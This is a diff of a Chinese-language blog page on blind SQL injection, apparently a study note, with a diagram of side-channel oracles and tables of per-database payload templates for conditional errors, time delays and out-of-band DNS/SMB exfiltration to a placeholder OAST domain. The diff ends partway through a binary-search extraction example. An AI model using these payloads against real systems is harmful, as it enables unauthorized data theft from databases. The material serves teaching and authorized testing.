@@ -20,28 +20,31 @@
   <title>网络与应用安全：盲注 SQL 注入的观测通道 - Wxi's Blog</title>
 
   
-    <meta name="description" content="整理盲注 SQL 注入中的条件响应、条件错误、时间延迟和带外交互。">
+    <meta name="description" content="系统分析盲注 SQL 注入的侧信道预言机模型，涵盖布尔响应、条件报错、时间延迟与 OOB 外带机制、二分搜索复杂度及多层防御策略。">
 <meta property="og:type" content="website">
 <meta property="og:title" content="盲注 SQL 注入的观测通道">
 <meta property="og:url" content="https://wxi7641.github.io/wiki/netsec/blind-sql-injection/">
 <meta property="og:site_name" content="Wxi&#39;s Blog">
-<meta property="og:description" content="整理盲注 SQL 注入中的条件响应、条件错误、时间延迟和带外交互。">
+<meta property="og:description" content="系统分析盲注 SQL 注入的侧信道预言机模型，涵盖布尔响应、条件报错、时间延迟与 OOB 外带机制、二分搜索复杂度及多层防御策略。">
 <meta property="og:locale" content="zh_CN">
 <meta property="og:image" content="https://basis-4317.oss-cn-beijing.aliyuncs.com/new/sleep.png">
 <meta property="article:published_time" content="2026-07-16T16:00:00.000Z">
-<meta property="article:modified_time" content="2026-08-03T16:00:00.000Z">
+<meta property="article:modified_time" content="2026-07-16T16:00:00.000Z">
 <meta property="article:author" content="Wxi">
+<meta property="article:tag" content="网络安全">
+<meta property="article:tag" content="Web安全">
 <meta property="article:tag" content="SQL注入">
-<meta property="article:tag" content="盲注">
-<meta property="article:tag" content="PortSwigger">
+<meta property="article:tag" content="portswigger">
 <meta name="twitter:card" content="summary">
 <meta name="twitter:image" content="https://basis-4317.oss-cn-beijing.aliyuncs.com/new/sleep.png">
   
   
   
-  <meta name="keywords" content=",,">
+  <meta name="keywords" content=",,,">
 
   <!-- feed -->
+  
+    <link rel="alternate" href="/atom.xml" title="Wxi's Blog" type="application/atom+xml">
   
 
   <link rel="stylesheet" href="/css/main.css?v=1.33.1">
@@ -53,7 +56,7 @@
 
   
 
-  <script type="application/ld+json">{"@context":"https://schema.org","@type":"Website","@id":"https://wxi7641.github.io/wiki/netsec/blind-sql-injection/","author":{"@type":"Person","name":"Wxi","sameAs":["https://wxi7641.github.io/","https://github.com/wxi7641"],"image":"https://basis-4317.oss-cn-beijing.aliyuncs.com/new/sleep.png"},"name":"盲注 SQL 注入的观测通道","description":"整理盲注 SQL 注入中的条件响应、条件错误、时间延迟和带外交互。","url":"https://wxi7641.github.io/wiki/netsec/blind-sql-injection/","keywords":["技术笔记","Java","MySQL","Networking","网络安全","阅读随笔"]}</script>
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"Website","@id":"https://wxi7641.github.io/wiki/netsec/blind-sql-injection/","author":{"@type":"Person","name":"Wxi","sameAs":["https://wxi7641.github.io/","https://github.com/wxi7641"],"image":"https://basis-4317.oss-cn-beijing.aliyuncs.com/new/sleep.png"},"name":"盲注 SQL 注入的观测通道","description":"系统分析盲注 SQL 注入的侧信道预言机模型，涵盖布尔响应、条件报错、时间延迟与 OOB 外带机制、二分搜索复杂度及多层防御策略。","url":"https://wxi7641.github.io/wiki/netsec/blind-sql-injection/","keywords":["技术笔记","Java","MySQL","Networking","网络安全","阅读随笔"]}</script>
   <link rel="stylesheet" href="/css/custom-effects.css">
 </head>
 <body><div class="sitebg"><div class="siteblur"></div></div>
@@ -63,7 +66,7 @@
 <div class="l_body content" id="start" layout="page" type="tech" ><aside class="l_left"><div class="sidebg"></div><div class="leftbar-container">
 
 
-<header class="header"><div class="logo-wrap"><div class="icon"><img no-lazy class="icon" src="https://gcore.jsdelivr.net/gh/cdn-x/placeholder@1.0.12/image/2779789.png" onerror="javascript:this.classList.add('error');this.src='https://gcore.jsdelivr.net/gh/cdn-x/placeholder@1.0.12/image/2659360.svg';"></div><a class="title" href="/wiki/netsec/"><div class="main">网络与应用安全</div></a></div></header>
+<header class="header"><div class="logo-wrap"><div class="icon"><img no-lazy class="icon" src="/images/wiki/netsec.svg" onerror="javascript:this.classList.add('error');this.src='https://gcore.jsdelivr.net/gh/cdn-x/placeholder@1.0.12/image/2659360.svg';"></div><a class="title" href="/wiki/netsec/"><div class="main">网络与应用安全</div></a></div></header>
 
 
 <div class="search-wrapper" id="search-wrapper"><form class="search-form"><a class="search-button" onclick="document.getElementById(&quot;search-input&quot;).focus();"><svg t="1705074644177" viewBox="0 0 1025 1024" version="1.1" xmlns="http://www.w3.org/2000/svg" p-id="1560" width="200" height="200"><path d="M1008.839137 935.96571L792.364903 719.491476a56.783488 56.783488 0 0 0-80.152866 0 358.53545 358.53545 0 1 1 100.857314-335.166073 362.840335 362.840335 0 0 1-3.689902 170.145468 51.248635 51.248635 0 1 0 99.217358 26.444296 462.057693 462.057693 0 1 0-158.255785 242.303546l185.930047 185.725053a51.248635 51.248635 0 0 0 72.568068 0 51.248635 51.248635 0 0 0 0-72.978056z" p-id="1561"></path><path d="M616.479587 615.969233a50.428657 50.428657 0 0 0-61.498362-5.534852 174.655348 174.655348 0 0 1-177.525271 3.484907 49.403684 49.403684 0 0 0-58.833433 6.76482l-3.074918 2.869923a49.403684 49.403684 0 0 0 8.609771 78.10292 277.767601 277.767601 0 0 0 286.992355-5.739847 49.403684 49.403684 0 0 0 8.404776-76.667958z" p-id="1562"></path></svg></a><input type="text" class="search-input" id="search-input" placeholder="站内搜索"></form><div id="search-result"></div><div class="search-no-result">没有找到内容！</div></div>
@@ -74,7 +77,7 @@
 </div>
 <div class="widgets">
 
-<widget class="widget-wrapper doc-tree post-list"><div class="widget-header dis-select"><span class="name">网络与协议</span></div><div class="widget-body fs14"><a class="link" href="/wiki/netsec/#start"><span class="toc-text">网络与应用安全</span></a><a class="link" href="/wiki/netsec/dns/"><span class="toc-text">DNS详细信息</span></a><a class="link" href="/wiki/netsec/intro-to-lan/"><span class="toc-text">Intro to LAN 局域网入门</span></a><a class="link" href="/wiki/netsec/osi-model/"><span class="toc-text">OSI Model 局域网入门</span></a><a class="link" href="/wiki/netsec/packets-and-frames/"><span class="toc-text">Packets & Frames 数据包与帧</span></a><a class="link" href="/wiki/netsec/what-is-networking/"><span class="toc-text">What is Networking</span></a></div><div class="widget-header dis-select"><span class="name">Web 安全原理</span></div><div class="widget-body fs14"><a class="link" href="/wiki/netsec/sql-injection/"><span class="toc-text">SQL 注入：查询上下文、检测方式与防御</span></a><a class="link" href="/wiki/netsec/sql-injection-union-attacks/"><span class="toc-text">SQL 注入中的 UNION 查询</span></a><a class="link active" href="/wiki/netsec/blind-sql-injection/"><span class="toc-text">盲注 SQL 注入的观测通道</span><svg class="active-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="currentColor" d="M21 11.098v4.993c0 3.096 0 4.645-.734 5.321c-.35.323-.792.526-1.263.58c-.987.113-2.14-.907-4.445-2.946c-1.02-.901-1.529-1.352-2.118-1.47a2.225 2.225 0 0 0-.88 0c-.59.118-1.099.569-2.118 1.47c-2.305 2.039-3.458 3.059-4.445 2.945a2.238 2.238 0 0 1-1.263-.579C3 20.736 3 19.188 3 16.091v-4.994C3 6.81 3 4.666 4.318 3.333C5.636 2 7.758 2 12 2c4.243 0 6.364 0 7.682 1.332C21 4.665 21 6.81 21 11.098" opacity=".5"/><path fill="currentColor" d="M9 5.25a.75.75 0 0 0 0 1.5h6a.75.75 0 0 0 0-1.5z"/></svg></a><a class="link" href="/wiki/netsec/websocket-security/"><span class="toc-text">WebSocket 安全测试：消息、握手与会话边界</span></a><a class="link" href="/wiki/netsec/portswigger/"><span class="toc-text">Web 缓存欺骗：缓存键、路径解析与防御</span></a></div></widget>
+<widget class="widget-wrapper doc-tree post-list"><div class="widget-header dis-select"><span class="name">网络与协议</span></div><div class="widget-body fs14"><a class="link" href="/wiki/netsec/#start"><span class="toc-text">网络与应用安全</span></a><a class="link" href="/wiki/netsec/dns/"><span class="toc-text">DNS详细信息</span></a><a class="link" href="/wiki/netsec/intro-to-lan/"><span class="toc-text">Intro to LAN 局域网入门</span></a><a class="link" href="/wiki/netsec/osi-model/"><span class="toc-text">OSI Model OSI 七层模型</span></a><a class="link" href="/wiki/netsec/packets-and-frames/"><span class="toc-text">Packets & Frames 数据包与帧</span></a><a class="link" href="/wiki/netsec/what-is-networking/"><span class="toc-text">What is Networking 网络基础</span></a></div><div class="widget-header dis-select"><span class="name">Web 安全原理</span></div><div class="widget-body fs14"><a class="link" href="/wiki/netsec/sql-injection/"><span class="toc-text">SQL 注入：查询上下文、检测方式与防御</span></a><a class="link" href="/wiki/netsec/sql-injection-union-attacks/"><span class="toc-text">SQL 注入中的 UNION 查询</span></a><a class="link active" href="/wiki/netsec/blind-sql-injection/"><span class="toc-text">盲注 SQL 注入的观测通道</span><svg class="active-icon" xmlns="http://www.w3.org/2000/svg" width="32" height="32" viewBox="0 0 24 24"><path fill="currentColor" d="M21 11.098v4.993c0 3.096 0 4.645-.734 5.321c-.35.323-.792.526-1.263.58c-.987.113-2.14-.907-4.445-2.946c-1.02-.901-1.529-1.352-2.118-1.47a2.225 2.225 0 0 0-.88 0c-.59.118-1.099.569-2.118 1.47c-2.305 2.039-3.458 3.059-4.445 2.945a2.238 2.238 0 0 1-1.263-.579C3 20.736 3 19.188 3 16.091v-4.994C3 6.81 3 4.666 4.318 3.333C5.636 2 7.758 2 12 2c4.243 0 6.364 0 7.682 1.332C21 4.665 21 6.81 21 11.098" opacity=".5"/><path fill="currentColor" d="M9 5.25a.75.75 0 0 0 0 1.5h6a.75.75 0 0 0 0-1.5z"/></svg></a><a class="link" href="/wiki/netsec/websocket-security/"><span class="toc-text">WebSocket 安全测试：消息、握手与会话边界</span></a><a class="link" href="/wiki/netsec/portswigger/"><span class="toc-text">Web 缓存欺骗：缓存键、路径解析与防御</span></a></div></widget>
 
 <widget class="widget-wrapper post-card"><div class="widget-header dis-select"><span class="name">更多：Security</span></div><div class="widget-body"><a class="item wiki" href="/wiki/pentest/"><span class="title">靶场实战</span><span class="excerpt">PortSwigger、Hack The Box、pwn.college 等授权靶场的实战记录。</span></a></div></widget>
 
@@ -95,7 +98,7 @@
   <div class="content">
     <div class="top bread-nav footnote"><div class="left"><div class="flex-row" id="breadcrumb"><a class="cap breadcrumb" href="/">主页</a>
 <span class="sep"></span><a class="cap breadcrumb" id="menu" href="/wiki/">探索</a><span class="sep"></span><a class="cap breadcrumb" id="proj" href="/wiki/netsec/">网络与应用安全</a></div>
-<div class="flex-row" id="post-meta"><span class="text created">发布于：<time datetime="2026-07-17">2026-07-17</time></span></div>
+<div class="flex-row" id="post-meta"><span class="text created">发布于：<time datetime="2026-07-16T16:00:00.000Z">2026-07-17</time></span></div>
 </div></div>
     
     <div class="bottom only-title">
@@ -108,35 +111,276 @@
     
   </div>
   </div>
-<article class="md-text content"><p>盲注 SQL 注入表示应用执行了可控查询，但响应不直接包含查询结果。攻击仍然需要一个可观测通道：页面差异、错误状态、响应时间或数据库产生的带外网络请求。</p>
-<h2 id="条件响应"><a href="#条件响应" class="headerlink" title="条件响应"></a>条件响应</h2><p>应用可能根据查询是否返回记录，显示不同的页面片段。以分析 Cookie 为例：</p>
-<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="attribute">Cookie</span><span class="punctuation">: </span>TrackingId=u5YD3PapBcR4lN3e7Tj4</span><br></pre></td></tr></table></figure>
+<article class="md-text content"><p>当应用程序存在<a href="/wiki/netsec/sql-injection/">SQL 注入</a>但不在 HTTP 响应中直接输出查询结果或数据库错误信息时，常规的<a href="/wiki/netsec/sql-injection-union-attacks/">UNION 查询回显</a>无法生效。然而，只要数据库引擎确实执行了被改写的查询逻辑，应用响应状态、异常处理路径、响应耗时或数据库对外网络行为仍可能形成可观测的<strong>侧信道（Side Channel）</strong>，这一类场景称为<strong>盲注（Blind SQL Injection）</strong>。</p>
+<h2 id="侧信道预言机模型"><a href="#侧信道预言机模型" class="headerlink" title="侧信道预言机模型"></a>侧信道预言机模型</h2><p>从信息论视角看，同步盲注通过向数据库提交一系列返回布尔值的谓词断言 $P$，把原本不可见的查询结果压缩为每次请求 1 比特的可观测输出（<code>Oracle(P) -&gt; &#123;True, False&#125;</code>）：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line">                    +------------------------------------------+</span><br><span class="line">谓词断言 P ───────► |  应用服务 + 数据库引擎 (查询结果被丢弃)    |</span><br><span class="line">                    +--------------------+---------------------+</span><br><span class="line">                                         │</span><br><span class="line">          ┌──────────────────────────────┼──────────────────────────────┐</span><br><span class="line">          ▼                              ▼                              ▼</span><br><span class="line">   [布尔内容差异]                  [条件异常状态]                  [条件耗时差异]</span><br><span class="line">   页面片段 / 长度 / 重定向         HTTP 500 vs 200                延迟 N 秒 vs 立即返回</span><br><span class="line">          │                              │                              │</span><br><span class="line">          └──────────────────────────────┼──────────────────────────────┘</span><br><span class="line">                                         ▼</span><br><span class="line">                     二元预言机输出 Oracle(P) ∈ &#123;True, False&#125;</span><br><span class="line">                   (配合二分搜索，逐字符重构任意长度的字符串数据)</span><br><span class="line"></span><br><span class="line">同步响应完全不可观测时：</span><br><span class="line">数据库内核扩展 / 网络函数 ──► DNS / HTTP 出口请求 ──► 协作域名日志 (OOB 多字节外带)</span><br></pre></td></tr></table></figure>
 
-<p>服务端查询可能类似：</p>
+<p>理解预言机模型可以避免一项常见安全误区：<strong>隐藏查询结果和关闭详细错误页面仅消除了直接回显，并未消除 SQL 注入漏洞本身</strong>。</p>
+<h2 id="布尔型条件响应"><a href="#布尔型条件响应" class="headerlink" title="布尔型条件响应"></a>布尔型条件响应</h2><p>部分业务路径虽不展示数据库内容，但会根据查询是否命中记录改变页面局部元素。典型场景是用于访问统计的 <code>TrackingId</code> Cookie：</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/</span> <span class="meta">HTTP/1.1</span></span><br><span class="line"><span class="attribute">Host</span><span class="punctuation">: </span>example.com</span><br><span class="line"><span class="attribute">Cookie</span><span class="punctuation">: </span>TrackingId=u5YD3PapBcR4lN3e7Tj4</span><br></pre></td></tr></table></figure>
+
+<p>后端若直接拼接 Cookie 查询是否存在记录：</p>
 <figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> TrackingId</span><br><span class="line"><span class="keyword">FROM</span> TrackedUsers</span><br><span class="line"><span class="keyword">WHERE</span> TrackingId <span class="operator">=</span> <span class="string">&#x27;u5YD3PapBcR4lN3e7Tj4&#x27;</span>;</span><br></pre></td></tr></table></figure>
 
-<p>若输入可控，可以分别提交恒真和恒假条件，并比较稳定标记：</p>
-<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">... AND &#x27;1&#x27;=&#x27;1</span><br><span class="line">... AND &#x27;1&#x27;=&#x27;2</span><br></pre></td></tr></table></figure>
+<p>应用在查到记录时渲染特定提示（例如 <code>Welcome back</code>），未查到时不渲染。授权测试中通过提交逻辑相反的成对断言即可验证该布尔通道：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">逻辑恒真对照: TrackingId=u5YD3PapBcR4lN3e7Tj4&#x27; AND &#x27;1&#x27;=&#x27;1  --&gt; 响应包含 &quot;Welcome back&quot;</span><br><span class="line">逻辑恒假对照: TrackingId=u5YD3PapBcR4lN3e7Tj4&#x27; AND &#x27;1&#x27;=&#x27;2  --&gt; 响应缺失 &quot;Welcome back&quot;</span><br></pre></td></tr></table></figure>
 
-<p>状态码相同不代表响应相同。正文中特定文本、长度、重定向位置或后续业务状态都可能成为真假通道。</p>
-<h2 id="按字符推断数据"><a href="#按字符推断数据" class="headerlink" title="按字符推断数据"></a>按字符推断数据</h2><p>存在稳定布尔通道后，可以测试目标值的长度和每个字符。例如用 <code>SUBSTRING</code> 判断首字符是否大于某个值，再通过二分搜索缩小范围。</p>
-<p>函数名称和索引起点因数据库而异：Oracle 常用 <code>SUBSTR</code>，Microsoft SQL Server、PostgreSQL 和 MySQL 支持的具体语法也不完全一致。有效载荷必须与已识别的数据库匹配。</p>
-<p>自动化提取会产生大量请求，应在授权范围内设置速率，并记录请求与结论的对应关系。</p>
-<h2 id="条件错误"><a href="#条件错误" class="headerlink" title="条件错误"></a>条件错误</h2><p>页面对真假条件没有差异时，可以构造仅在条件成立时触发的数据库错误。应用若把未处理异常转换为 500 响应，就形成另一个布尔通道。</p>
-<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">condition is true  -&gt; evaluate an invalid expression -&gt; error response</span><br><span class="line">condition is false -&gt; evaluate a valid expression   -&gt; normal response</span><br></pre></td></tr></table></figure>
+<p>判断布尔通道是否成立不能只看 HTTP 状态码。即使真假条件均返回 <code>200 OK</code>，响应正文长度、特定 DOM 节点、HTTP 重定向目标、响应头（如 <code>Set-Cookie</code> &#x2F; <code>ETag</code>）或后续业务状态变化都可能成为稳定的二元观测信号。对应授权实验记录见<a href="/wiki/pentest/lab-blind-sql-injection-conditional-responses/">条件响应盲注 Lab</a>。</p>
+<h2 id="条件报错预言机"><a href="#条件报错预言机" class="headerlink" title="条件报错预言机"></a>条件报错预言机</h2><p>当页面无论查询是否返回行都呈现完全一致的静态内容，但后端未对数据库运行时异常做静默兜底（直接返回 <code>500 Internal Server Error</code>）时，可以利用 SQL 条件分支构造<strong>仅在谓词为真时触发的运行时异常</strong>：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">条件为真 (True)  ──► 求值非法表达式（除零 / 非法类型转换 / 子查询多行）──► HTTP 500</span><br><span class="line">条件为假 (False) ──► 求值合法表达式（返回常量或空串）                ──► HTTP 200</span><br></pre></td></tr></table></figure>
 
-<p>错误表达式、短路求值和类型转换都具有数据库差异。直接复制其他数据库的除零或转换语句可能始终报错、始终不报错，或者在优化阶段被改写。</p>
-<h2 id="条件时间延迟"><a href="#条件时间延迟" class="headerlink" title="条件时间延迟"></a>条件时间延迟</h2><p>应用完全隐藏查询结果和错误时，可以让数据库在条件成立时延迟：</p>
-<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">condition is true  -&gt; sleep for N seconds</span><br><span class="line">condition is false -&gt; return immediately</span><br></pre></td></tr></table></figure>
+<p>不同数据库的求值顺序、类型严格程度与除零策略差异显著，直接跨库复用表达式常导致“恒报错”或“恒不报错”：</p>
+<table>
+<thead>
+<tr>
+<th>数据库</th>
+<th>条件报错构造模式</th>
+<th>引擎特性与常见陷阱</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Oracle</td>
+<td><code>CASE WHEN (cond) THEN TO_CHAR(1/0) ELSE &#39;&#39; END</code>（配合 <code>FROM dual</code>）</td>
+<td>必须使用 <code>CASE WHEN</code> 保证惰性短路求值；若放在普通逻辑与条件中，查询优化器可能重排求值顺序导致恒报错</td>
+</tr>
+<tr>
+<td>PostgreSQL</td>
+<td><code>CASE WHEN (cond) THEN 1/(SELECT 0) ELSE 1 END</code> 或 <code>CAST((CASE WHEN (cond) THEN &#39;a&#39; ELSE &#39;1&#39; END) AS INT)</code></td>
+<td>对类型转换严格，非法 <code>CAST</code> 与除零均稳定触发运行时错误</td>
+</tr>
+<tr>
+<td>Microsoft SQL Server</td>
+<td><code>SELECT CASE WHEN (cond) THEN 1/0 ELSE NULL END</code></td>
+<td>除零直接抛出算术异常（Error 8134）</td>
+</tr>
+<tr>
+<td>MySQL</td>
+<td><code>CASE WHEN (cond) THEN (SELECT 1 UNION SELECT 2) ELSE 1 END</code> 或 <code>EXP(710)</code></td>
+<td><strong>经典陷阱</strong>：MySQL 默认非严格模式下 <code>1/0</code> 返回 <code>NULL</code> 而不报错，因此除零法往往失效；需改用标量子查询返回多行（Error 1242）或数值溢出触发异常</td>
+</tr>
+</tbody></table>
+<h2 id="条件时间延迟预言机"><a href="#条件时间延迟预言机" class="headerlink" title="条件时间延迟预言机"></a>条件时间延迟预言机</h2><p>当应用层同时屏蔽了查询结果与所有数据库异常（捕获异常后统一返回 <code>200 OK</code>）时，时间维度成为同步场景下最后可用的侧信道：让数据库仅在谓词为真时休眠固定时长 $T$ 秒，从而以响应时间区分真假。</p>
+<table>
+<thead>
+<tr>
+<th>数据库</th>
+<th>条件休眠原语</th>
+<th>备注与替代方案</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>PostgreSQL</td>
+<td><code>SELECT CASE WHEN (cond) THEN pg_sleep(5) ELSE pg_sleep(0) END</code></td>
+<td>原生支持，精度高且对 CPU 影响极小</td>
+</tr>
+<tr>
+<td>MySQL</td>
+<td><code>SELECT IF((cond), SLEEP(5), 0)</code></td>
+<td>需注意逻辑短路；禁用 <code>SLEEP</code> 时可用计算密集函数 <code>BENCHMARK()</code> 替代，但会显著拉高 CPU</td>
+</tr>
+<tr>
+<td>Microsoft SQL Server</td>
+<td><code>IF (cond) WAITFOR DELAY &#39;0:0:5&#39;</code></td>
+<td>属于语句级指令，通常需支持堆叠查询（分号分隔多条语句）</td>
+</tr>
+<tr>
+<td>Oracle</td>
+<td><code>DBMS_PIPE.RECEIVE_MESSAGE(&#39;a&#39;, 5)</code> 或高开销笛卡尔积子查询</td>
+<td>现代 Oracle 默认限制普通用户执行 <code>DBMS_PIPE</code>&#x2F;<code>DBMS_LOCK</code> 权限，常需退化为受控重查询</td>
+</tr>
+</tbody></table>
+<div class="tag-plugin colorful note" color="amber"><div class="title"><strong><p>时间盲注的两类工程风险与抖动控制</p>
+</strong></div><div class="body"><ol><li><strong>逐行执行引发的意外拒绝服务</strong>：在 <code>WHERE</code> 子句中直接调用 <code>SLEEP(5)</code> 时，数据库可能对表内<strong>每一行</strong>候选记录都执行一次休眠——若表有 10,000 行，单次请求便会拖垮数据库连接池。授权测试中必须先用唯一主键、<code>LIMIT 1</code> 或标量子查询将延迟严格收敛至最多触发 1 次。</li><li><strong>网络抖动与排队干扰</strong>：单次高延迟可能来自 GC 停顿、后端锁竞争或网络丢包重传。可靠判断必须先测量多组基准 RTT（建立 P95&#x2F;P99 基线），将延迟阈值 $T$ 设为显著大于基线波动（例如基线 200ms 时选用 5 秒），并对临界结论执行重复对照验证（如验证 $T&#x3D;3\text{s}$ 与 $T&#x3D;6\text{s}$ 时耗时是否呈线性比例放大）。</li></ol></div></div>
 
-<p>网络抖动、队列和服务负载也会影响响应时间。需要使用基准请求、重复样本和足够明显的时间差，避免把偶发慢请求解释成条件成立。</p>
-<h2 id="带外交互"><a href="#带外交互" class="headerlink" title="带外交互"></a>带外交互</h2><p>某些数据库功能可以发起 DNS 或 HTTP 请求。向唯一的 OAST 子域发送请求后，即使应用响应完全相同，也能从协作服务器日志确认 SQL 路径被执行。</p>
-<p>带外能力依赖数据库产品、网络出口策略、函数权限和 DNS 解析环境。没有收到交互只说明当前路径未被观测到，不能单独证明不存在注入。</p>
-<h2 id="防御"><a href="#防御" class="headerlink" title="防御"></a>防御</h2><p>盲注和有回显注入具有相同根因，修复仍是参数化查询和动态标识符允许列表。隐藏数据库错误只减少信息泄露，不会阻止被注入的查询执行。</p>
-<p>数据库最小权限、统一异常处理、请求速率监控和异常查询检测能够限制影响或提升发现能力，但不能替代查询结构与参数值的分离。</p>
+<h2 id="带外交互（OOB）通道"><a href="#带外交互（OOB）通道" class="headerlink" title="带外交互（OOB）通道"></a>带外交互（OOB）通道</h2><p>如果被注入的 SQL 在异步后台线程、消息队列消费者或批处理任务中执行，原始 HTTP 请求早已返回，同步响应内容、状态码与耗时均无法反映查询状态。此时若数据库实例拥有网络出口权限且启用了外部协议解析能力，可促使数据库发起 DNS 或 HTTP 查询，将数据编码进协作域名（OAST）的子域标签中实现外带观测：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">应用异步写入/触发 SQL ──► 数据库解析器调用外部协议原语</span><br><span class="line">                                 │</span><br><span class="line">                                 ▼</span><br><span class="line">                发起 DNS 查询: &lt;hex_data&gt;.&lt;unique_id&gt;.oast.example</span><br><span class="line">                                 │</span><br><span class="line">                                 ▼</span><br><span class="line">               内网递归 DNS ──► 互联网权威 DNS (协作服务端记录日志)</span><br></pre></td></tr></table></figure>
+
+<table>
+<thead>
+<tr>
+<th>数据库</th>
+<th>常见历史&#x2F;特定配置 OOB 原语</th>
+<th>环境前置约束</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Oracle</td>
+<td><code>EXTRACTVALUE(xmltype(...))</code>、<code>UTL_INADDR</code>、<code>UTL_HTTP</code></td>
+<td>现代 Oracle 补丁已修复旧版 XXE 路径，且 <code>UTL_*</code> 包受网络 ACL 与高权限严格控制</td>
+</tr>
+<tr>
+<td>Microsoft SQL Server</td>
+<td><code>master..xp_dirtree &#39;\\&lt;sub.domain&gt;\a&#39;</code></td>
+<td>依赖 Windows SMB&#x2F;UNC 路径解析与对应存储过程权限</td>
+</tr>
+<tr>
+<td>PostgreSQL</td>
+<td><code>COPY (SELECT ...) TO PROGRAM ...</code> 或 <code>dblink</code> 扩展</td>
+<td>需超级用户或特定角色权限与扩展支持</td>
+</tr>
+<tr>
+<td>MySQL</td>
+<td><code>SELECT LOAD_FILE(CONCAT(&#39;\\\\&#39;, data, &#39;.domain\\a&#39;))</code></td>
+<td>仅限 Windows 环境且受 <code>secure_file_priv</code> 配置与 <code>FILE</code> 权限严格限制</td>
+</tr>
+</tbody></table>
+<p>DNS 通道受限于域名协议规范（见<a href="/wiki/netsec/dns/">DNS详细信息</a>）：单段子域标签长度不得超过 <strong>63 字节</strong>，总域名长度不超过 <strong>253 字节</strong>，且仅允许安全字符集（通常需先转为十六进制或 Base32 编码）。在加固良好的生产环境中，数据库子网通常位于禁止直连公网的隔离区域，因此未观测到 OOB 交互并不等价于不存在注入缺陷。</p>
+<h2 id="字符推断与二分搜索复杂度"><a href="#字符推断与二分搜索复杂度" class="headerlink" title="字符推断与二分搜索复杂度"></a>字符推断与二分搜索复杂度</h2><p>无论是布尔响应、条件报错还是时间延迟，提取未知字符串值（如令牌、版本号或字段内容）通常分为两步：先确认字符串长度，再逐位确定字符编码。各数据库截取子串与获取字符编码的函数命名略有差异：</p>
+<ul>
+<li><strong>子串截取（1-based 索引）</strong>：Oracle 与 MySQL 常用 <code>SUBSTR(str, pos, 1)</code>，PostgreSQL 与 SQL Server 常用 <code>SUBSTRING(str, pos, 1)</code>（MySQL 也兼容 <code>SUBSTRING</code>）。</li>
+<li><strong>字符转码</strong>：主流数据库普遍支持 <code>ASCII(ch)</code>（返回单字节整数码值，可打印 ASCII 字符范围为 <code>32</code>–<code>126</code>，共 95 个字符；若限定小写字母加数字则仅 36 个字符）。</li>
+</ul>
+<h3 id="线性扫描与二分搜索开销对比"><a href="#线性扫描与二分搜索开销对比" class="headerlink" title="线性扫描与二分搜索开销对比"></a>线性扫描与二分搜索开销对比</h3><p>对每个未知字符逐一比对候选值（<code>=</code>）属于线性扫描，平均需要 $K&#x2F;2$ 次请求；改用有序比较（<code>&gt;</code> &#x2F; <code>&lt;=</code>）执行<strong>二分搜索</strong>，可将单字符探测次数稳定降至 $\lceil \log_2 K \rceil$：</p>
+<table>
+<thead>
+<tr>
+<th>搜索策略</th>
+<th>候选集大小 $K&#x3D;36$（<code>a-z0-9</code>）</th>
+<th>候选集大小 $K&#x3D;95$（可打印 ASCII）</th>
+<th>任意单字节 $K&#x3D;256$</th>
+<th>20 字符口令总请求量（$K&#x3D;95$）</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>线性扫描（平均）</td>
+<td>~18 次&#x2F;字符</td>
+<td>~48 次&#x2F;字符</td>
+<td>~128 次&#x2F;字符</td>
+<td>~960 次</td>
+</tr>
+<tr>
+<td>线性扫描（最坏）</td>
+<td>36 次&#x2F;字符</td>
+<td>95 次&#x2F;字符</td>
+<td>256 次&#x2F;字符</td>
+<td>1,900 次</td>
+</tr>
+<tr>
+<td>二分搜索（最坏）</td>
+<td><strong>6 次&#x2F;字符</strong></td>
+<td><strong>7 次&#x2F;字符</strong></td>
+<td><strong>8 次&#x2F;字符</strong></td>
+<td><strong>140 次</strong></td>
+</tr>
+</tbody></table>
+<p>以在可打印 ASCII 区间 <code>[32, 126]</code> 内定位目标字符 <code>&#39;m&#39;</code>（ASCII 码 <code>109</code>）为例，仅需 7 次布尔查询即可唯一收敛：</p>
+<table>
+<thead>
+<tr>
+<th>步数</th>
+<th>区间 <code>[L, R]</code></th>
+<th>中点 <code>mid</code></th>
+<th>断言 <code>ASCII(ch) &gt; mid</code></th>
+<th>预言机反馈</th>
+<th>更新区间</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td><code>[32, 126]</code></td>
+<td><code>79</code> (<code>&#39;O&#39;</code>)</td>
+<td><code>109 &gt; 79</code></td>
+<td>True</td>
+<td><code>[80, 126]</code></td>
